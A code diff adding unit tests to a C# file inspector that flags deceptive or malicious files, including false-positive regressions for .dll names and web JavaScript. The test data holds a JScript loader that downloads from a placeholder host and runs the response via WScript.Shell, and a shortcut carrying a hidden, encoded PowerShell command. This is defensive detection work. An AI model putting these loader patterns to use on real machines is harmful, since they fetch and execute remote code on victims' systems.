@@ -55,12 +55,44 @@ public sealed class InspectorTests
         Assert.Equal(level, verdict.Level);
     }
 
+    // The .dll names are real files that a scan of C:\Windows and C:\Program Files flagged before this rule
+    // was limited to types that start on a double-click. The last name carries a right-to-left mark, which is
+    // ordinary in Arabic and Hebrew file names.
     [Theory]
     [InlineData("index.min.js")]
     [InlineData("setup-1.2.3.exe")]
     [InlineData("my.tool.ps1")]
+    [InlineData("Windows.Data.Pdf.dll")]
+    [InlineData("Microsoft.Ceres.DocParsing.FormatHandlers.Docx.dll")]
+    [InlineData("تقرير\u200F2026.exe")]
     public void OrdinaryMultiPartNamesAreNotDeceptive(string name) =>
         Assert.Empty(FileInspector.Inspect(new(name, Text), None, None).Findings);
+
+    [Fact]
+    public void BrowserJavaScriptIsNotAScriptHostLoader()
+    {
+        // Regression: 31 of the 40 false positives in a scan of installed software were web scripts like this.
+        var web = "var r = new XMLHttpRequest(); r.open('GET', url); task.run(function () { eval(code); });";
+        Assert.Empty(FileInspector.Inspect(new("jquery.min.js", Encoding.UTF8.GetBytes(web)), None, None).Findings);
+
+        var host = Join("var h = new ActiveXObject('MSXML2.XML", "HTTP'); h.open('GET', 'http://example.invalid/a', false);",
+            " new ActiveXObject('WScript.Sh", "ell').Run(h.responseText);");
+        var verdict = FileInspector.Inspect(new("invoice.js", Encoding.UTF8.GetBytes(host)), None, None);
+        Assert.Contains(verdict.Findings, f => f.Code == "download-execute");
+    }
+
+    [Theory]
+    [InlineData(0)]
+    [InlineData(1)]
+    public void ShortcutArgumentsAreReadAtEitherByteAlignment(int padding)
+    {
+        var arguments = Join("power", "shell.exe -w hidden -e", "nc ", new string('Q', 40));
+        var shortcut = new byte[] { 0x4C, 0, 0, 0, 1, 0x14, 2, 0 }.Concat(new byte[padding])
+            .Concat(Encoding.Unicode.GetBytes(arguments)).ToArray();
+        var verdict = FileInspector.Inspect(new("Invoice.lnk", shortcut), None, None);
+        Assert.Contains(verdict.Findings, f => f.Code == "encoded-command");
+        Assert.Equal("block", verdict.Level);
+    }
 
     [Theory]
     [InlineData(SignatureState.Unsigned, "suspicious", 40)]
